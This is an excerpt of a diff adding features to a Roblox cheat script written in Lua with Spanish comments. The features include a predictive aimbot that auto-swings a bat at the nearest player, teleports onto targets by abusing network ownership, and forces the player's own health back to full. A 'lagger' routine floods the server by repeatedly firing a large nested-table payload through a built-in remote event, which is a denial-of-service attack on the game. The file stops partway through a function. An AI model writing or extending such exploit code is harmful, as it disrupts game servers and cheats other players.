+        if airborne and Z.airborneTime >= ZCFG.MIN_AIRBORNE_TIME then
+            bbPushHistory(Z.aerialVelocityHistory, Z.targetVelocity, 6)
+        elseif not airborne then
+            Z.aerialVelocityHistory = {}
+        end
+
+        local predictionVelocity = Z.smoothedVelocity
+        if airborne and #Z.aerialVelocityHistory > 0 then
+            local aerial = bbAverageVector(Z.aerialVelocityHistory)
+            predictionVelocity = Vector3.new(aerial.X, Z.targetVelocity.Y, aerial.Z) * ZCFG.AIR_CONTROL_FACTOR
+        end
+
+        -- Detecta cambios bruscos de dirección
+        local quickTurn = false
+        local horizontalVelocity = Vector3.new(Z.targetVelocity.X, 0, Z.targetVelocity.Z)
+        if horizontalVelocity.Magnitude > 5 then
+            local direction = horizontalVelocity.Unit
+            if Z.previousDirection and Z.previousDirection:Dot(direction) < 0.5 then
+                quickTurn = tick() - Z.lastDirectionChangeTime < ZCFG.DIRECTION_CHANGE_DETECTION_TIME
+                Z.lastDirectionChangeTime = tick()
+            end
+            Z.previousDirection = direction
+        end
+
+        local serverDelay = Z.currentPing + ZCFG.SERVER_TICKRATE
+        if quickTurn then serverDelay *= ZCFG.QUICK_DIRECTION_CHANGE_MULTIPLIER end
+
+        local predicted    = targetPos + predictionVelocity * serverDelay
+        local acceleration = bbAverageVector(Z.accelerationHistory)
+        predicted += acceleration * ZCFG.ACCELERATION_PREDICTION_WEIGHT * (serverDelay * serverDelay * 0.5)
+
+        local predictionTime = ZCFG.PREDICTION_TIME * 1.1
+        if airborne then
+            predicted += predictionVelocity * predictionTime
+            predicted += Vector3.new(0, -0.5 * ZCFG.GRAVITY * predictionTime * predictionTime, 0)
+        else
+            predicted += predictionVelocity * predictionTime
+        end
+
+        local flatPrediction = Vector3.new(predictionVelocity.X, 0, predictionVelocity.Z)
+        if flatPrediction.Magnitude > 1 then
+            predicted += flatPrediction.Unit * ZCFG.PREDICT_AHEAD
+        end
+
+        local toTarget = predicted - root.Position
+        bbRotateRoot(root, toTarget)
+
+        if (targetPos - root.Position).Magnitude <= ZCFG.ACTIVATE_DISTANCE
+        and tick() - Z.lastActivationTime >= 0.3 then
+            if bat then pcall(bat.Activate, bat) end
+            Z.lastActivationTime = tick()
+        end
+
+        if toTarget.Magnitude > ZCFG.MIN_FOLLOW_DISTANCE then
+            root.AssemblyLinearVelocity = toTarget.Unit * ZCFG.FOLLOW_SPEED
+        else
+            root.AssemblyLinearVelocity = Vector3.new(0, root.AssemblyLinearVelocity.Y * 0.5, 0)
+        end
+    end)
+end
+
+function BB.Toggle()
+    if BB.Enabled then BB.Stop() else BB.Start() end
+end
+
+-- ═══════════════════════════════════════════════════════════════
+-- Compat wrappers (API externa usada por UI / config / visuales)
+-- ═══════════════════════════════════════════════════════════════
+
+local function _aceSafeSave()
+    if type(saveAllSettings) == "function" then pcall(saveAllSettings) end
+end
+
+local function _aceCurrentSpeedMode()
+    if laggerCarryToggled then return "Lagger Carry" end
+    if laggerToggled      then return "Lagger" end
+    if speedMode          then return "Carry"  end
+    return "Normal"
+end
+
+_G.AceGetAntiBypassAimbotSpeed = function()
+    local mode = _aceCurrentSpeedMode()
+    if mode == "Lagger" or mode == "Lagger Carry" then
+        return tonumber(_G.AceAntiBypassLaggerAimbotSpeed) or 40
+    end
+    return tonumber(_G.AceAntiBypassAimbotSpeed) or 60
+end
+
+_G.AceRefreshAimbotVisual = function()
+    if _G.AceAimbotSetVisual then
+        _G.AceAimbotSetVisual(_G.AceAntiBypassAimbotOn == true)
+    end
+end
+
+_G.AceStartAntiBypassAimbot = function()
+    if _G.AceSafeModeTryStart and not _G.AceSafeModeTryStart() then
+        return false
+    end
+    if _G.AceStopAutoTPForAction then _G.AceStopAutoTPForAction() end
+    if _G.AceStopNormalAimbot    then _G.AceStopNormalAimbot()    end
+
+    selectedAimbotMode = "Bat Bypass"
+    _G.AceAntiBypassAimbotOn = true
+    SnowVS.BatBypass.ZCFG.FOLLOW_SPEED = _G.AceGetAntiBypassAimbotSpeed()
+    SnowVS.BatBypass.Start()
+
+    if _G.AceRefreshAimbotVisual then _G.AceRefreshAimbotVisual() end
+    _aceSafeSave()
+    return true
+end
+
+_G.AceStopAntiBypassAimbot = function(keepVisual)
+    SnowVS.BatBypass.Stop()
+    _G.AceAntiBypassAimbotOn = false
+    if keepVisual ~= false and _G.AceRefreshAimbotVisual then
+        _G.AceRefreshAimbotVisual()
+    end
+    _aceSafeSave()
+end
+
+_G.AceToggleSelectedAimbot = function()
+    if selectedAimbotMode == "Bat Bypass" then
+        if _G.AceAntiBypassAimbotOn then
+            _G.AceStopAntiBypassAimbot()
+        else
+            _G.AceStartAntiBypassAimbot()
+        end
+    end
+    if _G.AceRefreshAimbotVisual then _G.AceRefreshAimbotVisual() end
+    _aceSafeSave()
+end
+
+_G.AceAntiBypassStart = _G.AceStartAntiBypassAimbot
+_G.AceAntiBypassStop  = _G.AceStopAntiBypassAimbot
+
+function enableBatV2()
+    selectedAimbotMode = "Bat Bypass"
+    local ok = _G.AceStartAntiBypassAimbot()
+    if ok ~= false then
+        autoBatV2Enabled = true
+        if autoBatV2SetVisual then autoBatV2SetVisual(true) end
+        if batV2FloatingButton then
+            local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+            if btnFrame then paintFloatingBtn(btnFrame, true) end
+        end
+    end
+end
+
+function disableBatV2()
+    _G.AceStopAntiBypassAimbot()
+    autoBatV2Enabled = false
+    if autoBatV2SetVisual then autoBatV2SetVisual(false) end
+    if batV2FloatingButton then
+        local btnFrame = batV2FloatingButton:FindFirstChild("Frame")
+        if btnFrame then paintFloatingBtn(btnFrame, false) end
+    end
+end
+
+function toggleBatV2()
+    if autoBatV2Enabled then disableBatV2() else enableBatV2() end
+end
+
+_G.AceAntiBypassSaveToConfig = function(t)
+    t = t or {}
+    t.selectedAimbotMode              = selectedAimbotMode
+    t.ANTI_BYPASS_AIMBOT_SPEED        = _G.AceAntiBypassAimbotSpeed
+    t.ANTI_BYPASS_LAGGER_AIMBOT_SPEED = _G.AceAntiBypassLaggerAimbotSpeed
+    t.antiBypassAimbotEnabled         = _G.AceAntiBypassAimbotOn == true
+    return t
+end
+
+_G.AceAntiBypassLoadFromConfig = function(data)
+    if type(data) ~= "table" then return end
+    selectedAimbotMode = data.selectedAimbotMode or selectedAimbotMode
+    -- Migración de configs antiguas "Anti Bypass" → "Bat Bypass"
+    if selectedAimbotMode == "Anti Bypass" then
+        selectedAimbotMode = "Bat Bypass"
+    end
+    if selectedAimbotMode ~= "Bat Bypass" then
+        selectedAimbotMode = "Normal"
+    end
+    _G.AceAntiBypassAimbotSpeed =
+        tonumber(data.ANTI_BYPASS_AIMBOT_SPEED) or _G.AceAntiBypassAimbotSpeed or 60
+
+    if data.ANTI_BYPASS_LAGGER_AIMBOT_SPEED == nil
+       or tonumber(data.ANTI_BYPASS_LAGGER_AIMBOT_SPEED) == 58 then
+        _G.AceAntiBypassLaggerAimbotSpeed = 40
+    else
+        _G.AceAntiBypassLaggerAimbotSpeed =
+            tonumber(data.ANTI_BYPASS_LAGGER_AIMBOT_SPEED) or 40
+    end
+
+    _G.AceAntiBypassAimbotOn = data.antiBypassAimbotEnabled == true
+end
+
+-- ═══════════════════════════════════════════════════════════════
+-- TP BAT — Network Owner Teleport + Anti-Die + Lagger
+-- Keybind: KB.TPBat (default X)  |  Botón: createTpBatFloatingButton
+-- ═══════════════════════════════════════════════════════════════
+batDesyncTpEnabled = false
+batDesyncTpConn    = nil
+batDesyncTpSetVisual = nil
+local _tpBatUnwalkForced = false
+
+-- Compat externa (UI, safe mode, teclas, carga de config, etc.)
+_G.AlvaroTP = _G.AlvaroTP or {
+    conn           = nil,
+    on             = false,
+    h              = nil,
+    hrp            = nil,
+    hittingCooldown= false,
+    _charConn      = nil,
+}
+
+local _tpBatHitCooldown = false
+local _tpBatMaxRange    = 100
+
+-- ──────────────────────────────────────────────────────────────
+-- ANTI-DIE + LAGGER (integrados al TP BAT)
+-- ──────────────────────────────────────────────────────────────
+local _tpBatAntiDieThread = nil
+local _tpBatLagThread     = nil
+local _tpBatLagChain      = nil
+local _tpBatLagPayload    = nil
+
+local TP_LAG_KBPS     = 12000
+local TP_LAG_INTERVAL = 0.15
+local TP_LAG_DEPTH    = 12
+local TP_LAG_REPS     = 800
+
+local function tpBatStartAntiDie()
+    if _tpBatAntiDieThread then return end
+    _tpBatAntiDieThread = task.spawn(function()
+        while batDesyncTpEnabled do
+            pcall(function()
+                local char = LP.Character
+                if not char then task.wait(0.1) return end
+                local hum  = char:FindFirstChildOfClass("Humanoid")
+                local root = char:FindFirstChild("HumanoidRootPart")
+                if hum then
+                    if hum.Health <= 0 then
+                        hum.Health = hum.MaxHealth
+                    end
+                    if hum.PlatformStand then hum.PlatformStand = false end
+                    if hum.Sit then hum.Sit = false end
+                    local st = hum:GetState()
+                    if st == Enum.HumanoidStateType.Physics
+                       or st == Enum.HumanoidStateType.Ragdoll
+                       or st == Enum.HumanoidStateType.FallingDown then
+                        hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+                        hum:ChangeState(Enum.HumanoidStateType.Running)
+                    end
+                end
+                if root and sethiddenproperty then
+                    pcall(sethiddenproperty, root, "PhysicsRepRootPart", nil)
+                end
+                if char then
+                    for _, p in ipairs(char:GetDescendants()) do
+                        if p:IsA("BasePart") then p.CanCollide = false end
+                    end
+                end
+            end)
+            task.wait(0.05)
+        end
+        _tpBatAntiDieThread = nil
+    end)
+end
+
+local function tpBatStopAntiDie()
+    if _tpBatAntiDieThread then
+        pcall(task.cancel, _tpBatAntiDieThread)
+        _tpBatAntiDieThread = nil
+    end
+end
+
+local function tpBatBuildLagChain()
+    if _tpBatLagChain then return _tpBatLagChain end
+    local root = {}
+    local cur = root
+    for _ = 1, TP_LAG_DEPTH do
+        local n = {}
+        cur[1] = n
+        cur = n
+    end
+    _tpBatLagChain = root
+    return root
+end
+
+local function tpBatBuildLagPayload()
+    if _tpBatLagPayload then return _tpBatLagPayload end
+    local chain = tpBatBuildLagChain()
+    local payload = table.create(TP_LAG_REPS)
+    for i = 1, TP_LAG_REPS do payload[i] = chain end
+    _tpBatLagPayload = payload
+    return payload
+end
+
+local function tpBatSetKBPS(v)
+    pcall(function()
+        game:GetService("NetworkClient"):SetOutgoingKBPSLimit(v)
+    end)
+end
+
+local function tpBatFireLagPayload()
+    pcall(function()
+        local rrs = game:GetService("RobloxReplicatedStorage")
+        if rrs and rrs:FindFirstChild("SetPlayerBlockList") then
+            rrs.SetPlayerBlockList:FireServer(tpBatBuildLagPayload())
+        end
+    end)
+end
+
+local function tpBatStartLagger()
+    if _tpBatLagThread then return end
+    _tpBatLagThread = task.spawn(function()
+        task.wait(0.05)
+        while batDesyncTpEnabled do
+            tpBatSetKBPS(TP_LAG_KBPS)
+            tpBatFireLagPayload()
+            task.wait(TP_LAG_INTERVAL)
+        end
+        tpBatSetKBPS(0)
+        _tpBatLagThread = nil
+    end)
+end
+
+local function tpBatStopLagger()
+    if _tpBatLagThread then
+        pcall(task.cancel, _tpBatLagThread)
+        _tpBatLagThread = nil
+    end
+    tpBatSetKBPS(0)
+end
+
+-- ══════════════════════════════════════════════════════
+-- BAT
+-- ══════════════════════════════════════════════════════
+local function tpBatGetBat()
+    local character = LP.Character
+    if not character then return nil end
+    for _, tool in ipairs(character:GetChildren()) do
+        if tool:IsA("Tool") then
+            local name = tool.Name:lower()
+            if name:find("bat") or name:find("slap") then return tool end
+        end
+    end
+    local backpack = LP:FindFirstChild("Backpack")
+    if not backpack then return nil end
+    for _, tool in ipairs(backpack:GetChildren()) do
+        if tool:IsA("Tool") then
+            local name = tool.Name:lower()
+            if name:find("bat") or name:find("slap") then
+                local humanoid = character:FindFirstChildOfClass("Humanoid")
+                if humanoid then pcall(function() humanoid:EquipTool(tool) end) end
+                return tool
+            end
+        end
+    end
+    return nil
+end
+
+local function tpBatHit()
+    if _tpBatHitCooldown then return end
+    _tpBatHitCooldown = true
+    pcall(function()
+        local bat = tpBatGetBat()
+        if not bat then return end
+        bat:Activate()
+        local remote = bat:FindFirstChildWhichIsA("RemoteEvent")
+        if remote then remote:FireServer() end
+    end)
+    task.delay(0.08, function() _tpBatHitCooldown = false end)
+end
+
+-- ══════════════════════════════════════════════════════
+-- TARGETING
+-- ══════════════════════════════════════════════════════
+local function tpBatClosestPlayer(root)
+    local closest, distance = nil, math.huge
+    for _, player in ipairs(Players:GetPlayers()) do
+        local character  = player ~= LP and player.Character
+        local targetRoot = character and character:FindFirstChild("HumanoidRootPart")
+        local humanoid   = character and character:FindFirstChildOfClass("Humanoid")
+        if targetRoot and humanoid and humanoid.Health > 0 then
+            local candidateDistance = (root.Position - targetRoot.Position).Magnitude
+            if candidateDistance < distance then
+                closest, distance = player, candidateDistance
+            end
+        end
+    end
+    return closest, distance
+end
+
+-- ══════════════════════════════════════════════════════
+-- NETWORK OWNER TELEPORT
+-- ══════════════════════════════════════════════════════
+local function tpBatNetworkOwnerTeleport(root, targetRoot)
+    pcall(function() if root.SetNetworkOwner then root:SetNetworkOwner(nil) end end)
+    task.wait()
+    local targetPosition = targetRoot.Position + _V3new(0, 0.9, 0)
+    root.CFrame = _CFnew(targetPosition)
+    root.AssemblyLinearVelocity = targetRoot.AssemblyLinearVelocity
+    pcall(function() if root.SetNetworkOwner then root:SetNetworkOwner(LP) end end)
+end
+
+-- ══════════════════════════════════════════════════════
+-- UPDATE LOOP
+-- ══════════════════════════════════════════════════════
+local function tpBatUpdate()
+    if not batDesyncTpEnabled then return end
+    local character = LP.Character
+    local root      = character and character:FindFirstChild("HumanoidRootPart")
+    local humanoid  = character and character:FindFirstChildOfClass("Humanoid")
+    if not root or not humanoid then return end
+
+    local animator = humanoid:FindFirstChildOfClass("Animator")
+    if animator then
+        pcall(function()
+            for _, track in ipairs(animator:GetPlayingAnimationTracks()) do track:Stop() end
+        end)
+    end
+
+    local bat = tpBatGetBat()
+    if bat and bat.Parent ~= character then
+        pcall(function() humanoid:EquipTool(bat) end)
+    end
+
+    local target, distance = tpBatClosestPlayer(root)
+    if not target or distance > _tpBatMaxRange then return end
+    local targetRoot = target.Character and target.Character:FindFirstChild("HumanoidRootPart")
+    if not targetRoot then return end
+
+    tpBatNetworkOwnerTeleport(root, targetRoot)
+
+    local camera = workspace.CurrentCamera
+    if camera then
+        camera.CFrame = _CFnew(camera.CFrame.Position, targetRoot.Position)
+    end
+    tpBatHit()
+
+    pcall(function()
+        for _, part in ipairs(character:GetDescendants()) do
+            if part:IsA("BasePart") then part.CanCollide = false end
+        end
+    end)
+end
+
+-- ══════════════════════════════════════════════════════
+-- START / STOP / TOGGLE
+-- ══════════════════════════════════════════════════════
+function startAlvaroTP()
+    if batDesyncTpConn then
+        batDesyncTpConn:Disconnect()
+        batDesyncTpConn = nil
+    end
+
+    batDesyncTpEnabled = true
+    _G.AlvaroTP.on     = true
+    _G.AlvaroTP.conn   = nil
+    _tpBatHitCooldown  = false
+
+    local char = LP.Character
+    if char then
+        _G.AlvaroTP.h   = char:FindFirstChildOfClass("Humanoid")
+        _G.AlvaroTP.hrp = char:FindFirstChild("HumanoidRootPart")
+    end
+
+    batDesyncTpConn  = RunService.Heartbeat:Connect(tpBatUpdate)
+    _G.AlvaroTP.conn = batDesyncTpConn
+
+    -- Anti-Die + Lagger integrados
+    tpBatStartAntiDie()
+    tpBatStartLagger()
+
+    if batDesyncTpSetVisual then batDesyncTpSetVisual(true) end
+    updateTpBatButtonWithAntiDie(true)
+end
+
+function stopAlvaroTP()
+    batDesyncTpEnabled = false
+    _G.AlvaroTP.on     = false
+
+    if batDesyncTpConn then
+        batDesyncTpConn:Disconnect()
+        batDesyncTpConn = nil
+    end
+    _G.AlvaroTP.conn            = nil
+    _G.AlvaroTP.hittingCooldown = false
+    _tpBatHitCooldown           = false
+
+    -- Apagar Anti-Die + Lagger
+    tpBatStopAntiDie()
+    tpBatStopLagger()
+
+    local meRoot = _G.AlvaroTP.hrp
+    if meRoot and meRoot.Parent then
+        pcall(function()
+            if meRoot.SetNetworkOwner then meRoot:SetNetworkOwner(LP) end
+        end)
+    end
+
+    if batDesyncTpSetVisual then batDesyncTpSetVisual(false) end
+    updateTpBatButtonWithAntiDie(false)
+end
+
+function toggleAlvaroTP()
+    if batDesyncTpEnabled then stopAlvaroTP() else startAlvaroTP() end
+end
+
+UIS.InputBegan:Connect(function(inp, gp)
+    if gp then return end
+    if _G.AlvaroTP.on then
+        if inp.KeyCode == Enum.KeyCode.LeftShift or inp.KeyCode == Enum.KeyCode.RightShift then
+            pcall(function()
+                UIS.MouseBehavior = Enum.MouseBehavior.Default
+            end)
+        end
+    end
 end)
-local function toggleMenu()
-	State.guiVisible=not State.guiVisible
-	fadeMenu(State.guiVisible)
-	Config.request()
+
+-- Reenganche al respawn (guarda referencias de HRP/Humanoid)
+if _G.AlvaroTP._charConn then
+    pcall(function() _G.AlvaroTP._charConn:Disconnect() end)
+    _G.AlvaroTP._charConn = nil
 end
-clickButton.MouseButton1Click:Connect(toggleMenu)
-if Theme.i~=1 then
-	applyMenuBackground(Theme.i)
+local function tpBatSetupChar(char)
+    task.wait(0.15)
+    _G.AlvaroTP.h   = char and char:FindFirstChildOfClass("Humanoid") or nil
+    _G.AlvaroTP.hrp = char and char:FindFirstChild("HumanoidRootPart") or nil
+    if batDesyncTpEnabled and not batDesyncTpConn then
+        startAlvaroTP()
+    end
 end
-Config.load()
-task.spawn(function()
-	while true do
-		task.wait(3)
-		Config.trySave()
-	end
+_G.AlvaroTP._charConn = LP.CharacterAdded:Connect(function(char)
+    pcall(function() tpBatSetupChar(char) end)
 end)
+if LP.Character then
+    task.spawn(function() pcall(function() tpBatSetupChar(LP.Character) end) end)
+end
+
+function startBatDesyncTp()
+    if not _G.AmbitiousSafeModeTryStart() then return end
+    if not unwalkEnabled then
+        startUnwalk()
+        unwalkEnabled = true
+        _tpBatUnwalkForced = true
+        if setUnwalkVisual then setUnwalkVisual(true) end
+    end
+    startAlvaroTP()
+end
+
+function stopBatDesyncTp()
+    stopAlvaroTP()
+    if _tpBatUnwalkForced then
+        stopUnwalk()
+        unwalkEnabled = false
+        _tpBatUnwalkForced = false
+        if setUnwalkVisual then setUnwalkVisual(false) end
+    end
+end
+
+function toggleBatDesyncTp()
+    if batDesyncTpEnabled then
+        stopBatDesyncTp()
+    else
+        disableAllAimbots()
+        if autoLeftEnabled then
+            autoLeftEnabled = false; stopAutoLeft()
+            if autoLeftSetVisual then autoLeftSetVisual(false) end
+            if mobSetAutoLeft then mobSetAutoLeft(false) end
+        end
+        if autoRightEnabled then
+            autoRightEnabled = false; stopAutoRight()
+            if autoRightSetVisual then autoRightSetVisual(false) end
+            if mobSetAutoRight then mobSetAutoRight(false) end
+        end
+        startBatDesyncTp()
+    end
+    saveAllSettings()
+end
+
+function setTPBatVersion(_) end
+
+function updateTpBatButtonWithAntiDie(state)
+    if batDesyncTpSetVisual then batDesyncTpSetVisual(state) end
+end
+
+_G.AlvaroTPBat = {
+    toggle    = toggleAlvaroTP,
+    start     = startAlvaroTP,
+    stop      = stopAlvaroTP,
+    getStatus = function() return _G.AlvaroTP.on end,
+}
+
+-- ────────────────────────────────────────────────────────────────
+
+function findBat()
+    local char = LP.Character
+    if not char then return nil end
+    for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+        local t = char:FindFirstChild(name)
+        if t and t:IsA("Tool") then return t end
+    end
+    local bp = LP:FindFirstChildOfClass("Backpack")
+    if bp then
+        for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+            local t = bp:FindFirstChild(name)
+            if t and t:IsA("Tool") then
+                local hum = char:FindFirstChildOfClass("Humanoid")
+                if hum then pcall(function() hum:EquipTool(t) end) end
+                return t
+            end
+        end
+    end
+    for _, ch in ipairs(char:GetChildren()) do
+        if ch:IsA("Tool") and (ch.Name:lower():find("bat") or ch.Name:lower():find("slap")) then
+            return ch
+        end
+    end
+    return nil
+end
+
+function isBatTool(tool)
+    if not tool then return false end
+    for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+        if tool.Name == name then return true end
+    end
+    return tool.Name:lower():find("bat") or tool.Name:lower():find("slap")
+end
+
+function findBatForCounter()
+    local char = LP.Character
+    if not char then return nil end
+    local backpack = LP:FindFirstChildOfClass("Backpack")
+    for _, name in ipairs(BAT_COUNTER_SLAP_LIST) do
+        local tool = char:FindFirstChild(name) or (backpack and backpack:FindFirstChild(name))
+        if tool then return tool end
+    end
+    for _, child in ipairs(char:GetChildren()) do
+        if child:IsA("Tool") and (child.Name:lower():find("bat") or child.Name:lower():find("slap")) then
+            return child
+        end
+    end
+    if backpack then
+        for _, child in ipairs(backpack:GetChildren()) do
+            if child:IsA("Tool") and (child.Name:lower():find("bat") or child.Name:lower():find("slap")) then
+                return child
+            end
+        end
+    end
+    return nil
+end
+
+function swingBatForCounter(bat, character)
+    local humanoid = character:FindFirstChildOfClass("Humanoid")
+    if bat.Parent ~= character and humanoid then
+        pcall(function() humanoid:EquipTool(bat) end)
+        task.wait(0.05)
+    end
+    local remote = bat:FindFirstChildOfClass("RemoteEvent") or bat:FindFirstChildOfClass("RemoteFunction")
+    if remote and remote:IsA("RemoteEvent") then
+        pcall(function() remote:FireServer() end)
+        task.wait(0.1)
+        pcall(function() remote:FireServer() end)
+    else
+        pcall(function() bat:Activate() end)
+        task.wait(0.1)
+        pcall(function() bat:Activate() end)
+    end
+end
+
+batCounterDebounce = false
+
+function stopBatCounter()
+    if Conns.batCounter then
+        Conns.batCounter:Disconnect()
+        Conns.batCounter = nil
+    end
+    batCounterDebounce = false
+end
+
+function startBatCounter()
+    if Conns.batCounter then return end
+    Conns.batCounter = RunService.Heartbeat:Connect(function()
+        if not batCounterEnabled then return end
+        if batCounterDebounce then return end
+        local character = LP.Character
+        if not character then return end
+        local humanoid = character:FindFirstChildOfClass("Humanoid")
+        if not humanoid then return end
+        local state = humanoid:GetState()
+        if state == Enum.HumanoidStateType.Physics or state == Enum.HumanoidStateType.Ragdoll or state == Enum.HumanoidStateType.FallingDown then
+            batCounterDebounce = true
+            _suppressBodyLock()
+            task.spawn(function()
+                task.wait(0.15)
+                local bat = findBatForCounter()
+                if bat then swingBatForCounter(bat, character) end
+                task.wait(0.3)
+                batCounterDebounce = false
+                _unsuppressBodyLock(true)
+            end)
+        end
+    end)
+end
+
+function findMedusa()
+    local c = LP.Character
+    if not c then return nil end
+    for _, t in ipairs(c:GetChildren()) do
+        if t:IsA("Tool") then
+            local n = t.Name:lower()
+            if n:find("medusa") or n:find("head") or n:find("stone") then return t end
+        end
+    end
+    local bp = LP:FindFirstChild("Backpack")
+    if bp then
+        for _, t in ipairs(bp:GetChildren()) do
+            if t:IsA("Tool") then
+                local n = t.Name:lower()
+                if n:find("medusa") or n:find("head") or n:find("stone") then return t end
+            end
+        end
+    end
+    return nil
+end
+
+function useMedusaCounter()
+    if medusaDebounce then return end
+    if _tick() - medusaLastUsed < MEDUSA_COOLDOWN then return end
+    local c = LP.Character
+    if not c then return end
+    medusaDebounce = true
+    local med = findMedusa()
+    if not med then medusaDebounce = false; return end
+    if med.Parent ~= c then
+        local hum2 = c:FindFirstChildOfClass("Humanoid")
+        if hum2 then hum2:EquipTool(med) end
+    end
+    pcall(function() med:Activate() end)
+    medusaLastUsed = _tick()
+    medusaDebounce = false
+end
+
+function onAnchorChanged(part)
+    return part:GetPropertyChangedSignal("Anchored"):Connect(function()
+        if medusaCounterEnabled and part.Anchored and part.Transparency == 1 then useMedusaCounter() end
+    end)
+end
+
+function setupMedusaCounter(char)
+    for _, c in pairs(Conns.anchor) do pcall(function() c:Disconnect() end) end
+    Conns.anchor = {}
+    if not char or not medusaCounterEnabled then return end
+    for _, part in ipairs(char:GetDescendants()) do
+        if part:IsA("BasePart") then
+            table.insert(Conns.anchor, onAnchorChanged(part))
+        end
+    end
+    table.insert(Conns.anchor, char.DescendantAdded:Connect(function(part)
+        if part:IsA("BasePart") then
+            table.insert(Conns.anchor, onAnchorChanged(part))
+        end
+    end))
+end
+
+function stopMedusaCounter()
+    for _, c in pairs(Conns.anchor) do pcall(function() c:Disconnect() end) end
+    Conns.anchor = {}
+end
+
+local DROP_ASCEND_DURATION = 0.22
+local DROP_ASCEND_SPEED = 160
+local _dropConn = nil
+
+function stopDropBrainrot()
+    dropActive = false
+    if _dropConn then
+        _dropConn:Disconnect()
+        _dropConn = nil
+    end
+    for _, t in ipairs(dropConnections) do
+        if type(t) == "thread" then pcall(task.cancel, t)
+        elseif type(t) == "RBXScriptConnection" then pcall(t.Disconnect, t) end
+    end
+    dropConnections = {}
+    local c = LP.Character
+    if c then
+        local root = c:FindFirstChild("HumanoidRootPart")
+        if root then root.AssemblyLinearVelocity = _V3zero end
+    end
+    if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
+    if mobSetDropBR then mobSetDropBR(false) end
+end
+
+function runDropBrainrot()
+    if dropActive then return end
+    local char = LP.Character
+    local root = char and char:FindFirstChild("HumanoidRootPart")
+    local hum = char and char:FindFirstChildOfClass("Humanoid")
+    if not root or not hum then return end
+    if dropMode == 1 then
+        local speedH = 0
+        if root then
+            local vel = root.AssemblyLinearVelocity
+            speedH = _V3new(vel.X, 0, vel.Z).Magnitude
+        end
+        local cooldown = (speedH > 5) and 0.6 or 0.25
+        if _tick() - lastDropTime < cooldown then return end
+        lastDropTime = _tick()
+        dropActive = true
+        if dropBrainrotSetVisual then dropBrainrotSetVisual(true) end
+        if mobSetDropBR then mobSetDropBR(true) end
+        local wasAutoBat = false
+        if autoBatEnabled then
+            wasAutoBat = true
+            disableAutoBat()
+            if autoBatSetVisual then autoBatSetVisual(false) end
+            if mobSetAutoBat then mobSetAutoBat(false) end
+        end
+        local function finishDrop(threadRef)
+            if threadRef and dropConnections then
+                for i = #dropConnections, 1, -1 do
+                    if dropConnections[i] == threadRef then
+                        table.remove(dropConnections, i)
+                        break
+                    end
+                end
+            end
+            dropActive = false
+            local c = LP.Character
+            if c then
+                local r = c:FindFirstChild("HumanoidRootPart")
+                local h = c:FindFirstChildOfClass("Humanoid")
+                if r then
+                    r.AssemblyLinearVelocity = _V3zero
+                    r.AssemblyAngularVelocity = _V3zero
+                    if r.Position.Y < -100 then
+                        r.CFrame = _CFnew(r.Position.X, 5, r.Position.Z)
+                    end
+                    local rp = RaycastParams.new()
+                    rp.FilterDescendantsInstances = {c}
+                    rp.FilterType = Enum.RaycastFilterType.Exclude
+                    local rr = workspace:Raycast(r.Position, _V3new(0, -2000, 0), rp)
+                    if rr then
+                        local off = (h and h.HipHeight or 2) + (r.Size.Y / 2)
+                        r.CFrame = _CFnew(r.Position.X, rr.Position.Y + off, r.Position.Z)
+                    end
+                    if h and h.Health > 0 then h:ChangeState(Enum.HumanoidStateType.Running) end
+                end
+            end
+            if wasAutoBat then
+                enableAutoBat()
+                if autoBatSetVisual then autoBatSetVisual(true) end
+                if mobSetAutoBat then mobSetAutoBat(true) end
+            end
+            if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
+            if mobSetDropBR then mobSetDropBR(false) end
+        end
+        local flingThread = nil
+        flingThread = task.spawn(function()
+            local startTime = _tick()
+            while dropActive and (_tick() - startTime) < 0.25 do
+                RunService.Heartbeat:Wait()
+                local c = LP.Character
+                local r = c and c:FindFirstChild("HumanoidRootPart")
+                if not r then break end
+                local vel = r.AssemblyLinearVelocity
+                vel = _V3new(0, vel.Y, 0)
+                r.AssemblyLinearVelocity = vel * 10000 + _V3new(0, 10000, 0)
+                RunService.RenderStepped:Wait()
+                if r and r.Parent then r.AssemblyLinearVelocity = vel end
+                RunService.Stepped:Wait()
+                if r and r.Parent then r.AssemblyLinearVelocity = vel + _V3new(0, 0.1, 0) end
+            end
+            finishDrop(flingThread)
+        end)
+        table.insert(dropConnections, flingThread)
+        task.delay(0.35, function()
+            if dropActive then finishDrop(flingThread) end
+        end)
+        return
+    end
+    dropActive = true
+    if dropBrainrotSetVisual then dropBrainrotSetVisual(true) end
+    if mobSetDropBR then mobSetDropBR(true) end
+    local t0 = _tick()
+    if _dropConn then _dropConn:Disconnect() end
+    _dropConn = RunService.Heartbeat:Connect(function()
+        local c = LP.Character
+        local r = c and c:FindFirstChild("HumanoidRootPart")
+        if not r then
+            if _dropConn then _dropConn:Disconnect(); _dropConn = nil end
+            dropActive = false
+            if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
+            if mobSetDropBR then mobSetDropBR(false) end
+            return
+        end
+        if not dropActive then
+            if _dropConn then _dropConn:Disconnect(); _dropConn = nil end
+            if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
+            if mobSetDropBR then mobSetDropBR(false) end
+            return
+        end
+        if _tick() - t0 >= DROP_ASCEND_DURATION then
+            if _dropConn then _dropConn:Disconnect(); _dropConn = nil end
+            pcall(function()
+                local rp = RaycastParams.new()
+                rp.FilterDescendantsInstances = {c}
+                rp.FilterType = Enum.RaycastFilterType.Exclude
+                local rr = workspace:Raycast(r.Position, _V3new(0, -3000, 0), rp)
+                if rr then
+                    local hum2 = c:FindFirstChildOfClass("Humanoid")
+                    local off = ((hum2 and hum2.HipHeight) or 2) + (r.Size.Y / 2)
+                    r.CFrame = _CFnew(r.Position.X, rr.Position.Y + off, r.Position.Z)
+                    r.AssemblyLinearVelocity = _V3zero
+                    r.AssemblyAngularVelocity = _V3zero
+                end
+                if hum2 and hum2.Health > 0 then hum2:ChangeState(Enum.HumanoidStateType.Running) end
+            end)
+            dropActive = false
+            if dropBrainrotSetVisual then dropBrainrotSetVisual(false) end
+            if mobSetDropBR then mobSetDropBR(false) end
+            return
+        end
+        local lv = r.AssemblyLinearVelocity
